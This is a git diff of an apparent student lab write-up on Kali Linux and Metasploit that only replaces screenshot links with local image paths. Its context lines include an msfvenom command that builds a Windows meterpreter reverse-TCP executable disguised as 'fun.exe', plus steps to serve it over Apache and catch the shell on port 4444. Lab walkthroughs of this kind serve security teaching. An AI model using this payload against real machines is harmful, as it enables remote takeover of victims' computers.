@@ -25,7 +25,7 @@ Open terminal and try execute some kali linux commands
 
 Find the attackers ip address using ifconfig
 ## OUTPUT:
-<img width="733" height="455" alt="Screenshot 2026-11-19 212700" src="https://github.com/user-attachments/assets/273d67ff-7ae4-4435-9adb-693a5706f229" />
+<img width="733" height="498" alt="ifconfig" src="images/ifconfig.png" />
 
 
 
@@ -34,7 +34,7 @@ Find the attackers ip address using ifconfig
 Create a malicious executable file fun.exe using msfvenom command
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
 ## OUTPUT:
-<img width="742" height="155" alt="Screenshot 2026-11-19 212734" src="https://github.com/user-attachments/assets/e99bf04b-6de7-4f53-99e9-dc1568f9feb7" />
+<img width="742" height="135" alt="msfvenom" src="images/msfvenom.png" />
 
 
 
@@ -49,17 +49,17 @@ Start apache server
 sudo systemctl apache2 start
 ## OUTPUT:
 
-<img width="357" height="62" alt="image" src="https://github.com/user-attachments/assets/93fc645a-53cd-447b-9d8f-d5e0377d2b1a" />
+<img width="357" height="58" alt="start-apache2" src="images/start-apache2.png" />
 
 Check the status of apache2
 ## OUTPUT:
-<img width="958" height="452" alt="image" src="https://github.com/user-attachments/assets/e66d2676-864c-4c89-8bfe-af6bb4b929f8" />
+<img width="958" height="451" alt="apache2-status" src="images/apache2-status.png" />
 
 
 
 Invoke msfconsole:
 ## OUTPUT:
-<img width="957" height="621" alt="image" src="https://github.com/user-attachments/assets/5246da89-fa72-4613-814f-a96613fe5064" />
+<img width="957" height="653" alt="msfconsole" src="images/msfconsole.png" />
 
 
 
@@ -112,7 +112,7 @@ A list of network connections appears, including one to a remote port of 4444, a
 Notice the "PID/Program name" value for this connection, which is redacted 
 ## OUTPUT:
 
-<img width="715" height="711" alt="image" src="https://github.com/user-attachments/assets/e539121f-951a-434b-a630-3a774bc58015" />
+<img width="631" height="745" alt="netstat" src="images/netstat.png" />
 
 
 Post Exploitation
